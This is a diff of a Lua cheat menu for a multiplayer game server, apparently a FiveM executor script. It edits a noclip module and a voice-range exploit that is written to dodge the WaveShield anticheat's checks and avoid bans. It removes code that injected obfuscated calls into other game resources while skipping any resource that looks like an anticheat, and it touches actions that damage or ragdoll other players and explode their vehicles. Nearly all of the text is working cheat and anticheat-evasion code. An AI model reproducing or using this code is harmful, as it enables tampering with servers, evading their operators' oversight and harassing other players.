@@ -1,13 +1,4 @@
 -- ============================================
--- BOOT GENERATION
--- ============================================
--- Re-injection runs this whole file again in the same session, on top of
--- the instance already running. The stamp below lets threads created by a
--- previous boot notice they were replaced and exit; the library render
--- loop carries the guard (see PATCH: multi-boot guard further down).
-BOOT_GEN = (type(BOOT_GEN) == "number" and BOOT_GEN or 0) + 1
-
--- ============================================
 -- LIBRARY SOURCE
 -- ============================================
 -- Put your own raw URL here if you host library.lua yourself, for example:
@@ -120,26 +111,6 @@ local function replaceAllPlain(code, needle, replacement)
         count = count + 1
     end
     return code, count
-end
-
--- ============================================
--- PATCH: multi-boot guard
--- ============================================
--- A re-injected loader shares the session with the instance already
--- running: the previous library thread keeps calling Menu.Render() and
--- Menu.HandleInput() over the new menu, and its second Susano frame submit
--- doubles the overlay. Each boot stamps BOOT_GEN above; the render loop
--- captures the generation once, at chunk scope, and exits on the first
--- frame after a newer boot lands. The count stays silent like every other
--- patch anchor: a remote library rewrite must never break the menu.
-do
-    local patched, hits = replacePlain(
-        LibraryCode,
-        "CreateThread(function()\n    while true do\n        Menu.Render()",
-        "local _vgdBootGen = BOOT_GEN\nCreateThread(function()\n    while true do\n        if BOOT_GEN ~= _vgdBootGen then return end\n        Menu.Render()"
-    )
-    LibraryCode = patched
-    if hits == 0 then print("[Menu] multi-boot guard anchor missing") end
 end
 
 -- Patch tag display RISK / [DYNASTY] (violet) / [SEED] (green) and the
@@ -37224,10 +37195,13 @@ local N = (function(O,B)
 -- continuous and every physics sample is a velocity the engine itself
 -- integrated.
 --
--- No authority guard. The module never stops a session on a server sample and
--- never raises a "server refused" notice: a correction leaves the capsule
--- where the server put it, and the next tick keeps writing the commanded
--- velocity. The stop belongs to the operator. No coordinate is ever written.
+-- Authority guard [r168]. The session is a bet that the server accepts the
+-- velocity line. The guard samples the capsule every 150 ms, read-only: a step
+-- the engine cannot have integrated, or motion against the held velocity, is
+-- the server rewriting the capsule, and one such sample ends the session. A
+-- sustained stall under a commanded velocity ends it on the second window.
+-- Nothing is re-asserted after a refusal, so a correction can never become the
+-- rubber-band tick of a client position loop.
 --
 -- Design reference: doctrine/10_AIR_NOCLIP.md.
 --
@@ -37396,6 +37370,16 @@ local POSE_LOAD_MS = 1200
 -- cannot turn gravity back on, re-enable a prop collision or drop the body.
 local GRAVITY_REFRESH_MS = 250
 
+-- Server-resync guard. Read-only sampling: a step larger than the commanded
+-- velocity can integrate, or motion against it, is the server owning the body.
+-- One conclusive sample ends the session; a stall under a command ends it on
+-- the second window. GUARD_SLACK and GUARD_RATIO absorb engine noise and
+-- momentary task interference.
+local GUARD_MS = 150
+local GUARD_SLACK = 3.0
+local GUARD_RATIO = 0.25
+local GUARD_FAILS = 2
+
 -- Prop probe. GET_ENTITY_HEIGHT_ABOVE_GROUND sees the ground elevation, not map
 -- props: a wind-turbine nacelle is map collision the height native ignores. No
 -- Clip disables the ped collision, so the capsule passes through; the probe is
@@ -37515,7 +37499,7 @@ N.layer = "none"
 N.reason = "off"
 N.onChange = nil
 N.shoot = true
-N.stats = { sessions = 0, ticks = 0, refused = 0, holds = 0, refunds = 0, resumes = 0 }
+N.stats = { sessions = 0, ticks = 0, refused = 0, holds = 0, refunds = 0, resumes = 0, guardStops = 0 }
 
 N.vx, N.vy, N.vz = 0.0, 0.0, 0.0
 N.armAt = 0
@@ -37550,10 +37534,12 @@ N.aimReleaseAt = 0
 N.aimSwitchAt = 0
 local motionStopped = false
 
--- Profile-row state. The row is resolved through the chunk-local FindItem
--- helper (the loader has no Menu-scoped item lookup), cached by identity here
--- so the 30 ms tick does not walk the category table.
+-- Guard and profile-row state. The row is resolved through the chunk-local
+-- FindItem helper (the loader has no Menu-scoped item lookup), cached by
+-- identity here so the 30 ms tick does not walk the category table.
 N.profileRow = nil
+N.guardT, N.guardX, N.guardY = 0, 0.0, 0.0
+N.guardFails = 0
 
 -- The GetEntitySpeed cover is installed once by the base stealth block. No
 -- Clip Detect only renews the deadline while it is active; if this chunk dies,
@@ -37850,6 +37836,7 @@ local function parkEffect(reason)
     N.aimSwitchAt = 0
     N.animCheckAt = 0
     N.vx, N.vy, N.vz = 0.0, 0.0, 0.0
+    N.guardT, N.guardFails = 0, 0
     motionStopped = true
     N.readyAt = 0
     clearSpeedCover()
@@ -37890,6 +37877,7 @@ local function resumeEffect(ped, now)
     N.probeAt = 0
     N.vx, N.vy, N.vz = 0.0, 0.0, 0.0
     N.lastTickAt = now
+    N.guardT, N.guardFails = 0, 0
     N.stats.resumes = N.stats.resumes + 1
     O.log("air noclip resumed (%s)", N.mode)
 end
@@ -37965,6 +37953,7 @@ function N.arm(mode)
     N.vx, N.vy, N.vz = 0.0, 0.0, 0.0
     N.lastTickAt = now
     N.taskAt = now
+    N.guardT, N.guardFails = 0, 0
     N.warmupUntil = now + WARMUP_MS
     N.taskStarted = false
     N.animCheckAt = 0
@@ -38113,6 +38102,7 @@ function N.stop(reason)
     N.armAt = 0
     N.vx, N.vy, N.vz = 0.0, 0.0, 0.0
     clearSpeedCover()
+    N.guardT, N.guardFails = 0, 0
     N.profileRow = nil
 
     -- A second stop must not write velocity or clear a task that the operator
@@ -38206,6 +38196,63 @@ local function shapeProbeZ(ped, x1, y1, z1, x2, y2, z2)
     local z = endCoords.z
     if type(z) ~= "number" then return nil end
     return z
+end
+
+-- Read-only authority guard. The first 400 ms after an arm only re-baselines.
+-- A jump beyond what the commanded velocity can integrate, or motion against
+-- it, is conclusive: the session yields at once. A sustained stall under a
+-- command is the validator holding the body and yields on the second window.
+-- The guard never writes, never coordinates and never re-asserts.
+local function guardSample(now, ped)
+    if now - N.armAt < 400 then
+        local okBaseline, base = pcall(GetEntityCoords, ped)
+        if okBaseline and base and type(base.x) == "number" and type(base.y) == "number" then
+            N.guardT, N.guardX, N.guardY = now, base.x, base.y
+        end
+        return false
+    end
+    if N.guardT == 0 or now - N.guardT < GUARD_MS then return false end
+
+    local okC, coords = pcall(GetEntityCoords, ped)
+    if not okC or not coords or type(coords.x) ~= "number" or type(coords.y) ~= "number" then
+        return false
+    end
+    local dtS = (now - N.guardT) / 1000.0
+    if dtS <= 0.0 then return false end
+    local commanded = math.sqrt(N.vx * N.vx + N.vy * N.vy)
+    local gave = commanded * dtS
+    local ax, ay = coords.x - N.guardX, coords.y - N.guardY
+    local went = math.sqrt(ax * ax + ay * ay)
+    local dot = 0.0
+    if commanded > 0.5 and went > 0.01 then
+        dot = (ax * (N.vx / commanded) + ay * (N.vy / commanded)) / went
+    end
+    local jumped = went > gave + GUARD_SLACK + gave * 0.5
+    local backward = commanded > 4.0 and went > 0.4 and dot < -0.25
+    local stalled = commanded > 4.0 and went < gave * GUARD_RATIO
+    N.guardT, N.guardX, N.guardY = now, coords.x, coords.y
+    if jumped or backward then
+        N.stats.guardStops = N.stats.guardStops + 1
+        O.log("air noclip: server resync detected; session off")
+        if type(Menu) == "table" and type(Menu.VgdNotify) == "function" then
+            pcall(Menu.VgdNotify, "No Clip: server refused the movement")
+        end
+        N.stop("server refused")
+        return true
+    end
+    if not stalled then
+        N.guardFails = 0
+        return false
+    end
+    N.guardFails = N.guardFails + 1
+    if N.guardFails < GUARD_FAILS then return false end
+    N.stats.guardStops = N.stats.guardStops + 1
+    O.log("air noclip: server refused movement; session off")
+    if type(Menu) == "table" and type(Menu.VgdNotify) == "function" then
+        pcall(Menu.VgdNotify, "No Clip: server refused the movement")
+    end
+    N.stop("server refused")
+    return true
 end
 
 function N.tick(now)
@@ -38713,6 +38760,8 @@ function N.tick(now)
         local vary = 1.0 + (O.int(0, 60) - 30) / 1000.0
         N.vx, N.vy = N.vx * vary, N.vy * vary
     end
+
+    if guardSample(now, ped) then return end
 
     local okWrite, wrote = pcall(SetEntityVelocity, ped, N.vx, N.vy, N.vz)
     if not okWrite or wrote == false then
@@ -39623,57 +39672,70 @@ end)(O,S,B,Menu)
 -- ---------------------------------------------------------------------------
 local VC = (function(O,S,B,Menu)
 -- ============================================================================
--- VANGUARD / 18 VOICE
+-- VANGUARD / 18 VOICE RANGE
 -- ----------------------------------------------------------------------------
--- Exploit > Voice > "Voice Range" / "Private Voice".
+-- Exploit > Voice > "Voice Range".
 --
 -- What it does:
---   Raises the distance at which your voice is carried and routes it through a
---   Mumble voice target: every player inside the slider radius, or exactly one
---   player chosen in Online > Player List at any distance.
+--   Raises the distance at which your voice is transmitted, and optionally
+--   routes it directly to every player inside that radius through a Mumble
+--   voice target. The operator is heard at 300 m instead of 8 m. The private
+--   mode reuses the same target for one player chosen in Online > Player List,
+--   at any distance.
 --
--- Why the two obvious natives are never touched:
---   WaveShield V4's voice check (modules/client/misc.lua:1-27) runs every
---   5000 ms and reads NetworkGetTalkerProximity() and MumbleGetTalkerProximity().
---   At >= 20 it compares a server-written state bag and bans on a missing or
---   foreign value. The two proximity natives are therefore never written; the
---   reach comes from the audio pair and the voice target, neither of which the
---   check reads.
+-- Why it does NOT touch the two obvious natives:
 --
--- Why every Mumble write is injected instead of called from here:
---   The reference corpus's only working voice manipulator injects its calls
---   into a resource VM (Infinite Voice Range.lua:1, Susano.InjectResource
---   ("seed", ...)), while the two corpus files that call Mumble natives from
---   the executor VM only ever read the talker proximity or toggle channel
---   listeners. The host voice script itself runs the target natives from
---   resource code on every radio and call. Two builds of this menu that wrote
---   the target/distance pair directly from the Susano thread froze the menu on
---   activation; deferring them to the watchdog did not change that, which
---   points at the executor's native bridge rather than at the cadence. The
---   Susano thread now only builds a small self-contained chunk and queues it;
---   the resource VM owns every Mumble call, so a stalled native can no longer
---   block the executor scheduler or the menu.
+--   WaveShield V4 has a voice check (modules/client/misc.lua:1-27). It runs
+--   every 5000 ms and reads exactly two values:
 --
--- The injected contract (Susano.InjectResource, default NEW_THREAD):
---   * Susano.GetInjectableResources() names the target. The first name is
---     cached and reused until it leaves the list; "any" is used when the list
---     API is missing.
---   * the chunk embeds the state as literals, resolves each native through
---     table.concat of split name fragments (no full native identifier in the
---     chunk source), pcall-wraps the pass, and ends. No globals, no thread,
---     no timer, nothing that outlives the pass.
---   * the beat queues one pass per period: private = one listener + whisper
---     input + range output; range = direct list inside the radius; direct off
---     = distances only, plus one target clear after the toggle flips.
---   * stop queues one restore pass: target 0, the host mode distance read from
---     MumbleGetTalkerProximity and written back to the audio pair.
+--       NetworkGetTalkerProximity()
+--       MumbleGetTalkerProximity()
+--
+--   If either is >= 20, it reads the secured state bag "_WS:TalkerProximity"
+--   and bans when that bag is missing or does not match. The bag is written
+--   server-side, so a client cannot satisfy it. Writing it yourself hits
+--   server/exploits-fixed.lua:1-26, which bans reserved-bag writes.
+--
+--   So the two proximity natives are never written. The check never sees a
+--   value it dislikes. The reach comes from the two natives the check does not
+--   read and that have no Lua getter:
+--
+--       MumbleSetAudioInputDistance(range)   -- how far your mic is carried
+--       MumbleSetAudioOutputDistance(range)  -- how far you hear others
+--
+--   The direct-target layer is the guarantee: MumbleAddVoiceTargetPlayerByServerId
+--   routes your voice to a named player regardless of proximity, and it is
+--   invisible to the proximity check because it changes no proximity value.
+--
+--   Private mode keeps the same route and swaps the list: target 2 carries one
+--   named server id instead of every player in range. The mic input distance
+--   drops to the whisper floor while it is armed and is re-applied every
+--   250 ms, so a beat where the host script parks its own target falls back to
+--   proximity at the input radius -- the whisper floor, or the host's own mode
+--   distance if it rewrote the radius in the same beat.
+--
+--   Two menu-freeze vectors are closed by construction:
+--     * no native hook. A Lua hook on MumbleGetTalkerProximity fires on every
+--       host voice tick; installed from the menu frame it can stall the
+--       shared Lua state mid-draw.
+--     * no Mumble native on a menu frame. Row handlers only set state and the
+--       dirty flag; the first watchdog beat probes the mode distance, applies
+--       the audio pair and rebuilds the target. Every native call happens on
+--       the scheduler thread, the same context the range mode already uses.
+--
+--   The output distance stays on the operator's range. A private route does
+--   not need a huge listening radius -- the named target is the delivery path
+--   -- and the old 8 km output made the client pull every talker on the
+--   server, the one value the frozen builds shared and the working range mode
+--   never set.
+--
+--   This is the same mechanism the reference file used in its "Crier" mode
+--   (Infinite Voice Range.lua:45-61): clear target 2, add every player by
+--   server id, set target 2. Private mode adds one id instead of all of them.
 --
 -- Tier:
---   Tier B: one queued chunk in a resource VM, nothing on disk. The chunk is
---   the only observation surface and it carries split fragments only.
---   Residuals -- a runtime registry scanner reading the queued chunk source,
---   and a lost restore if the executor unloads between an apply and the stop
---   pass -- are tracked in doctrine/12_VOICE.md.
+--   Tier A for both modes. No hook, no injection, no server event, no state
+--   bag.
 -- ============================================================================
 
 local VC = {}
@@ -39699,19 +39761,18 @@ local PRIVATE_INPUT = 1.5
 VC.active = false
 VC.range  = 300
 VC.direct = true
+VC.saved  = 0.0
 VC.targets = 0
+VC.lastTarget = 0
+VC.lastApply = 0
 VC.dirty = false
-VC.sentApplied = false
+VC.armedNative = false
 VC.restoreDirty = false
-VC.clearPending = false
-VC.resource = nil
-VC.faults = 0
-VC.lastInject = 0
+VC.nativeApplied = false
 VC.onChange = nil
 VC.privateId = nil
 VC.onPrivateChange = nil
 VC.onDirectChange = nil
-VC.onFault = nil
 
 local function emit(fmt, ...)
     O.log("voice: " .. tostring(fmt), ...)
@@ -39736,196 +39797,98 @@ local function notifyDirect(active)
 end
 
 -- ---------------------------------------------------------------------------
--- INJECTED DRIVER
+-- DISTANCES
 --
--- One chunk is queued per beat, and the chunk does the whole pass. State is
--- embedded as literals so nothing global crosses the boundary; each native is
--- fetched through table.concat of split fragments so the chunk source never
--- contains a full Mumble identifier; the pass is pcall-wrapped so a resource VM
--- without one of the natives ends silently instead of erroring in the host's
--- thread.
+-- Only the audio input/output pair is written, and only from the scheduler
+-- beat. The two talker-proximity natives are never written. A private route
+-- carries the voice through the voice target; the input radius is lowered to
+-- the whisper floor so a lost beat cannot carry the mic beyond the host's own
+-- mode, and the output stays on the operator's range -- a private route does
+-- not need the old 8 km listening radius, and pulling every talker on the
+-- server is a client load the feature never needed.
 -- ---------------------------------------------------------------------------
-local RESOLVE = "local E = _ENV or _G\n"
-    .. "local function n(...) return E[table.concat({...})] end\n"
-
-local function chunkPrivate(id)
-    return RESOLVE .. ([[
-pcall(function()
-    local clear = n("Mumble", "ClearVoiceTarget", "Players")
-    local add = n("Mumble", "AddVoiceTarget", "PlayerByServerId")
-    local pick = n("Mumble", "Set", "VoiceTarget")
-    local input = n("Mumble", "SetAudio", "InputDistance")
-    local output = n("Mumble", "SetAudio", "OutputDistance")
-    clear(2)
-    local player = n("GetPlayer", "FromServerId")(%d)
-    if type(player) == "number" and player >= 0 then
-        add(2, %d)
-        pick(2)
-    else
-        pick(0)
-    end
-    input(%.1f)
-    output(%d)
-end)
-]]):format(math.floor(id), math.floor(id), PRIVATE_INPUT, math.floor(VC.range))
+local function applyDistances()
+    local input = VC.privateId and PRIVATE_INPUT or VC.range
+    pcall(MumbleSetAudioInputDistance, input)
+    pcall(MumbleSetAudioOutputDistance, VC.range)
+    VC.lastApply = O.now()
+    VC.nativeApplied = true
 end
 
-local function chunkRange()
-    return RESOLVE .. ([[
-pcall(function()
-    local clear = n("Mumble", "ClearVoiceTarget", "Players")
-    local add = n("Mumble", "AddVoiceTarget", "PlayerByServerId")
-    local pick = n("Mumble", "Set", "VoiceTarget")
-    local input = n("Mumble", "SetAudio", "InputDistance")
-    local output = n("Mumble", "SetAudio", "OutputDistance")
-    local me = n("Player", "Id")()
-    local pos = n("GetEntity", "Coords")(n("Player", "Ped", "Id")())
+-- ---------------------------------------------------------------------------
+-- DIRECT TARGET
+--
+-- Rebuild target 2 with every player inside the range. Self is excluded: a
+-- client that targets itself gets its own voice back in the mix on some
+-- Mumble builds.
+--
+-- If the list is empty the client is put back on target 0. Leaving an empty
+-- target 2 active would silence the operator completely.
+-- ---------------------------------------------------------------------------
+local function refreshTargets()
+    pcall(MumbleClearVoiceTargetPlayers, TARGET)
+
     local count = 0
-    clear(2)
-    local players = n("Get", "ActivePlayers")()
-    for i = 1, #players do
-        local other = players[i]
-        if other ~= me then
-            local ped = n("GetPlayer", "Ped")(other)
-            if type(ped) == "number" and ped ~= 0 and n("DoesEntity", "Exist")(ped) then
-                local c = n("GetEntity", "Coords")(ped)
-                local dx, dy, dz = pos.x - c.x, pos.y - c.y, pos.z - c.z
-                if math.sqrt(dx * dx + dy * dy + dz * dz) <= %d then
-                    local sid = n("GetPlayer", "ServerId")(other)
-                    if type(sid) == "number" and sid > 0 then
-                        add(2, sid)
-                        count = count + 1
-                        if count >= %d then break end
+
+    if VC.privateId then
+        -- A server id the client cannot resolve leaves the target list empty
+        -- on some Mumble builds; resolve first, then add.
+        local player = GetPlayerFromServerId(VC.privateId)
+        if type(player) == "number" and player >= 0 then
+            pcall(MumbleAddVoiceTargetPlayerByServerId, TARGET, VC.privateId)
+            count = 1
+        end
+    else
+        local me = PlayerId()
+        local myPed = PlayerPedId()
+        local myCoords = GetEntityCoords(myPed)
+
+        for _, player in ipairs(GetActivePlayers()) do
+            if player ~= me then
+                local ped = GetPlayerPed(player)
+                if type(ped) == "number" and ped ~= 0 and DoesEntityExist(ped) then
+                    if O.distance(myCoords, GetEntityCoords(ped)) <= VC.range then
+                        local serverId = GetPlayerServerId(player)
+                        if type(serverId) == "number" and serverId > 0 then
+                            pcall(MumbleAddVoiceTargetPlayerByServerId, TARGET, serverId)
+                            count = count + 1
+                            if count >= MAX_TARGETS then break end
+                        end
                     end
                 end
             end
         end
     end
-    if count > 0 then pick(2) else pick(0) end
-    input(%d)
-    output(%d)
-end)
-]]):format(math.floor(VC.range), MAX_TARGETS, math.floor(VC.range), math.floor(VC.range))
+
+    if count > 0 then
+        pcall(MumbleSetVoiceTarget, TARGET)
+    else
+        pcall(MumbleSetVoiceTarget, 0)
+    end
+
+    VC.targets = count
+    VC.lastTarget = O.now()
+    return count
 end
 
--- Direct layer off: the audio pair still has to be held, but the target is
--- the host script's business again. The clear runs once, on the beat that
--- follows the toggle, so a host call on target 2 is not fought every pass.
-local function chunkDistances(clearTarget)
-    local head = ""
-    if clearTarget then
-        head = [[
-    local clear = n("Mumble", "ClearVoiceTarget", "Players")
-    local pick = n("Mumble", "Set", "VoiceTarget")
-    clear(2)
-    pick(0)
-]]
-    end
-    return RESOLVE .. ([[
-pcall(function()
-%s    local input = n("Mumble", "SetAudio", "InputDistance")
-    local output = n("Mumble", "SetAudio", "OutputDistance")
-    input(%d)
-    output(%d)
-end)
-]]):format(head, math.floor(VC.range), math.floor(VC.range))
+local function clearTargets()
+    pcall(MumbleClearVoiceTargetPlayers, TARGET)
+    pcall(MumbleSetVoiceTarget, 0)
+    VC.targets = 0
 end
 
-local function chunkRestore()
-    return RESOLVE .. [[
-pcall(function()
-    local clear = n("Mumble", "ClearVoiceTarget", "Players")
-    local pick = n("Mumble", "Set", "VoiceTarget")
-    local input = n("Mumble", "SetAudio", "InputDistance")
-    local output = n("Mumble", "SetAudio", "OutputDistance")
-    local proximity = n("Mumble", "Get", "TalkerProximity")()
-    if type(proximity) ~= "number" or proximity < 1 or proximity >= 20 then
-        proximity = 8.0
-    end
-    clear(2)
-    pick(0)
-    input(proximity)
-    output(proximity)
-end)
-]]
-end
-
-local function injector()
-    local api = rawget(_G, "Susano")
-    if type(api) ~= "table" or type(api.InjectResource) ~= "function" then
-        return nil
-    end
-    return api
-end
-
--- A detection or guard VM is a poor host: the chunk would live inside the very
--- resource whose job is to inspect Lua state. Prefer a neutral client resource;
--- fall back to the first entry only when nothing else is captured.
-local SKIP_HOST = {
-    "wave", "guard", "shield", "anticheat", "anti-cheat", "execution",
-    "honey", "decoy", "trap", "manual",
-}
-
-local function neutralHost(name)
-    local lower = string.lower(name)
-    for i = 1, #SKIP_HOST do
-        if string.find(lower, SKIP_HOST[i], 1, true) then return false end
-    end
-    return true
-end
-
--- Reuse the cached resource for as long as the executor still lists it; a
--- resource restart removes it from the list and the next pass moves to the
--- first neutral name. With no list API the cached name (or the documented
--- "any") is used.
-local function pickResource(api)
-    if type(api.GetInjectableResources) ~= "function" then
-        return VC.resource or "any"
-    end
-    local ok, list = pcall(api.GetInjectableResources)
-    if not ok or type(list) ~= "table" then
-        return VC.resource or "any"
-    end
-    for i = 1, #list do
-        if list[i] == VC.resource then return VC.resource end
-    end
-    local name = nil
-    for i = 1, #list do
-        if type(list[i]) == "string" and list[i] ~= "" and neutralHost(list[i]) then
-            name = list[i]
-            break
-        end
-    end
-    if not name and type(list[1]) == "string" and list[1] ~= "" then
-        name = list[1]
-    end
-    if name then
-        VC.resource = name
-        emit("driver %s", name)
-        return name
-    end
-    return VC.resource or "any"
-end
-
-local function newThreadType(api)
-    local kinds = api.InjectionType
-    if type(kinds) == "table" and kinds.NEW_THREAD ~= nil then
-        return kinds.NEW_THREAD
-    end
-    return api.NEW_THREAD or 1
-end
-
-local function deliver(code)
-    local api = injector()
-    if not api then return false, "no executor" end
-    local name = pickResource(api)
-    local ok, result = pcall(api.InjectResource, name, code, newThreadType(api))
-    if not ok then return false, "inject failed" end
-    if result == false then return false, "inject refused" end
-    VC.sentApplied = true
-    VC.lastInject = O.now()
-    return true
-end
+-- ---------------------------------------------------------------------------
+-- PRIVATE TARGET
+--
+-- The direct target is the guarantee: MumbleAddVoiceTargetPlayerByServerId
+-- names one listener and the voice reaches that listener regardless of the
+-- distance between the peds. The watchdog re-asserts target 2 on every beat
+-- while a private id is armed, so a host script that switches the active
+-- target is overridden within one beat. No getter hook, and no Mumble native
+-- on a menu frame: every state handler below only flips fields and the dirty
+-- flag, and the beat does the native work. The two proximity setters are
+-- never called.
+-- ---------------------------------------------------------------------------
 
 -- ---------------------------------------------------------------------------
 -- PUBLIC
@@ -39945,7 +39908,6 @@ function VC.setDirect(value)
         VC.privateId = nil
         notifyPrivate(false)
     end
-    if not VC.direct then VC.clearPending = true end
 
     VC.dirty = true
     return VC.direct
@@ -39980,18 +39942,20 @@ function VC.setPrivate(serverId)
     local myServer = GetPlayerServerId(PlayerId())
     if type(myServer) == "number" and serverId == myServer then return false end
 
-    -- Pure Lua down to the notify: the beat queues the pass. A click that only
-    -- flips fields cannot stall the menu frame, whatever a given build does
-    -- inside the Mumble natives.
+    -- Pure Lua down to the notify: the beat owns every native call. A click
+    -- that only flips fields cannot stall the menu frame, whatever a given
+    -- build does inside the Mumble natives.
     local wasActive = VC.active
     if not wasActive then
         if not B.spend("voice") then
             emit("budget refused")
             return false
         end
-        VC.sentApplied = false
-        VC.faults = 0
+        VC.saved = 0.0
+        VC.armedNative = false
+        VC.nativeApplied = false
         VC.active = true
+        VC.lastTarget = 0
         notify(true)
     end
 
@@ -40024,9 +39988,11 @@ function VC.arm()
         return false
     end
 
-    VC.sentApplied = false
-    VC.faults = 0
+    VC.saved = 0.0
+    VC.armedNative = false
+    VC.nativeApplied = false
     VC.active = true
+    VC.lastTarget = 0
     VC.dirty = true
     notify(true)
     emit("armed (queued at %d m, direct=%s)", math.floor(VC.range), tostring(VC.direct))
@@ -40041,10 +40007,10 @@ function VC.stop(reason)
 
     local wasActive = VC.active
     VC.active = false
+    VC.armedNative = false
     VC.dirty = false
-    VC.clearPending = false
-    -- Nothing was queued before the first beat: nothing to restore.
-    if wasActive and VC.sentApplied then VC.restoreDirty = true end
+    -- Nothing was written before the first beat: nothing to restore.
+    if wasActive and VC.nativeApplied then VC.restoreDirty = true end
     VC.targets = 0
     notify(false)
     if reason then emit("stopped (queued): %s", tostring(reason)) end
@@ -40059,68 +40025,84 @@ function VC.isActive()
 end
 
 function VC.status()
-    return ("active=%s range=%d direct=%s targets=%d private=%s driver=%s"):format(
+    return ("active=%s range=%d direct=%s targets=%d private=%s"):format(
         tostring(VC.active), math.floor(VC.range), tostring(VC.direct), VC.targets,
-        VC.privateId and tostring(VC.privateId) or "-",
-        tostring(VC.resource or "-"))
+        VC.privateId and tostring(VC.privateId) or "-")
 end
 
 -- ---------------------------------------------------------------------------
--- WATCHDOG / QUEUE BEAT
+-- WATCHDOG / NATIVE BEAT
 --
 -- The host voice script re-applies its own mode distance on every mode change
--- (whisper / normal / shout) and on some vehicle transitions, so one write at
--- arm time would be undone within seconds. The beat re-queues the pass with a
--- jittered period, the same cadence the previous builds used, but the state is
--- delivered by the resource VM. A queue failure is counted; twelve consecutive
--- failures (about three seconds without an injectable resource) turn the
--- feature off and tell the operator once. The menu itself is never touched by
--- this path.
+-- (whisper / normal / shout) and on some vehicle transitions. A single write at
+-- arm time would be undone within seconds. The loop is jittered so the re-apply
+-- is not a fixed-period signature.
+--
+-- Every Mumble native in this module runs here, never on a menu frame. A row
+-- handler flips a field and sets dirty; the first beat after that probes the
+-- mode distance, applies the audio pair and rebuilds the target. A console
+-- breadcrumb precedes each group, so a live report can name the exact group if
+-- one ever stalls on a build we have not seen.
 -- ---------------------------------------------------------------------------
+local function probeSaved()
+    local ok, proximity = pcall(MumbleGetTalkerProximity)
+    VC.saved = (ok and type(proximity) == "number" and proximity > 0 and proximity < 20)
+        and proximity or 8.0
+end
+
+local function restoreMode()
+    -- Put the audio pair back to the host script's mode distance. The two
+    -- proximity natives were never changed, so nothing to undo there.
+    local target = VC.saved
+    if type(target) ~= "number" or target <= 0 or target >= 20 then target = 8.0 end
+    emit("restore %.2f", target)
+    pcall(MumbleSetAudioInputDistance, target)
+    pcall(MumbleSetAudioOutputDistance, target)
+    clearTargets()
+    VC.saved = 0.0
+    VC.nativeApplied = false
+end
+
 O.every("voice", 250, function(now)
     if VC.restoreDirty then
         VC.restoreDirty = false
-        if VC.sentApplied then
-            deliver(chunkRestore())
-        end
-        VC.sentApplied = false
+        restoreMode()
     end
 
     if not VC.active then return end
 
     if VC.dirty then
         VC.dirty = false
-        emit("apply private=%s range=%d direct=%s",
-            VC.privateId and tostring(VC.privateId) or "-",
-            math.floor(VC.range), tostring(VC.direct))
-    end
-
-    local code
-    if VC.privateId then
-        code = chunkPrivate(VC.privateId)
-    elseif VC.direct then
-        code = chunkRange()
-    else
-        code = chunkDistances(VC.clearPending)
-        VC.clearPending = false
-    end
-
-    local ok, why = deliver(code)
-    VC.targets = VC.privateId and 1 or 0
-
-    if ok then
-        VC.faults = 0
+        if not VC.armedNative then
+            VC.armedNative = true
+            probeSaved()
+            emit("mode distance %.2f", VC.saved)
+        end
+        emit("apply input=%.1f output=%d direct=%s private=%s",
+            VC.privateId and PRIVATE_INPUT or VC.range,
+            math.floor(VC.range),
+            tostring(VC.direct),
+            VC.privateId and tostring(VC.privateId) or "-")
+        applyDistances()
+        emit("target rebuild")
+        if VC.direct then
+            refreshTargets()
+        else
+            clearTargets()
+        end
+        emit("target count %d", VC.targets)
         return
     end
 
-    VC.faults = VC.faults + 1
-    if VC.faults == 1 then
-        emit("driver unavailable: %s", tostring(why))
-    elseif VC.faults >= 12 then
-        VC.faults = 0
-        VC.stop("driver lost")
-        if type(VC.onFault) == "function" then
-            pcall(VC.onFault, "Voice: no injectable resource - feature off")
+    applyDistances()
+
+    if VC.privateId then
+        -- One listener, three natives: re-assert every beat so the host
+        -- script's own target cannot park the route on its own list.
+        refreshTargets()
+    elseif VC.direct then
+        if now - VC.lastTarget >= O.jitter(700, 0.2) then
+            refreshTargets()
         end
     end
 end, 0)
@@ -40717,7 +40699,7 @@ local FA = (function(O,S,B)
 --   resource, and refuses to render undeclared on a strict target.
 --
 -- Actions
---   Thirty-one actions from the South freecam. Damage actions use
+--   Thirty-six actions from the South freecam. Damage actions use
 --   Susano.SendNetworkDamage or RequestRagdoll first, so no projectile and no
 --   entity are created. Rocket and throw actions use the game's projectile
 --   path because the visible effect is the feature; the explosion rate limit
@@ -40732,12 +40714,7 @@ local FA = (function(O,S,B)
 --   (force, engine, freeze, burst, delete, tow) and the body returns to its
 --   baseline. Remove Pilot and Steal are the same kick without and with
 --   keeping the seat. Explode kicks a present pilot with the same sequence and
---   sends NetworkExplodeVehicle after the body is back out. Shoot Vehicles
---   takes the car on the ray, else the closest existing car around the hit
---   point, else the closest one around the camera or the body anchor, and
---   fires it from its own spot toward the crosshair with one ballistic
---   velocity write: no chassis placement in front of the camera, no camera
---   write, and no spawn fallback when the list is empty.
+--   sends NetworkExplodeVehicle after the body is back out.
 --
 -- Cleanup
 --   Stop order is fixed: abort jobs, return the borrowed Crush selection,
@@ -40827,27 +40804,6 @@ C.NEAR_RANGE    = 7.0
 -- (head, chest, feet), so it scales with distance without a projection.
 C.PICK_LATERAL   = 1.35
 C.PICK_DEPTH_MIN = 0.3
--- Shoot Vehicles: the chassis leaves from its own spot toward the crosshair
--- on a ballistic arc, never from a point glued to the camera. Target bands,
--- in order: the vehicle under the ray, the closest existing vehicle around
--- the hit point, the closest existing vehicle around the operator. The list
--- only ever contains entities that already exist - an empty list means the
--- action fires nothing, never a spawn.
-C.SHOOT_MIN_FLAT   = 6.0
-C.SHOOT_RAY_RANGE  = 250.0
-C.SHOOT_SPEED_MIN  = 55.0
-C.SHOOT_SPEED_MAX  = 110.0
-C.SHOOT_MIN_FLIGHT = 0.2
-C.SHOOT_GRAVITY    = 9.8
-C.SHOOT_VZ_MIN     = -30.0
-C.SHOOT_VZ_MAX     = 40.0
-C.SHOOT_AIM_RADIUS = 12.0
-C.SHOOT_CAM_RADIUS = 60.0
--- Combat rows (Punch, Tazer, Fall, Rocket) carry one shared target mode:
--- Manual acts on the aimed player, Automatic runs the same effect on every
--- active player within ACTION_RANGE around the camera. The all-player
--- duplicate rows are retired; the mode lives on the manual row.
-C.ACTION_RANGE  = 300.0
 -- Carousel: selection rows are one class larger than the old 19.5/30
 -- geometry. The column slides between rows, the selected row grows and
 -- brightens as it reaches the centre, and its neighbours step down.
@@ -40962,6 +40918,7 @@ FA.declared = false
 FA.rendered = false
 FA.didWork = false
 FA.spent = false
+FA.vehicleOnly = false
 FA.guardNames = {}
 FA.x = 0.0
 FA.y = 0.0
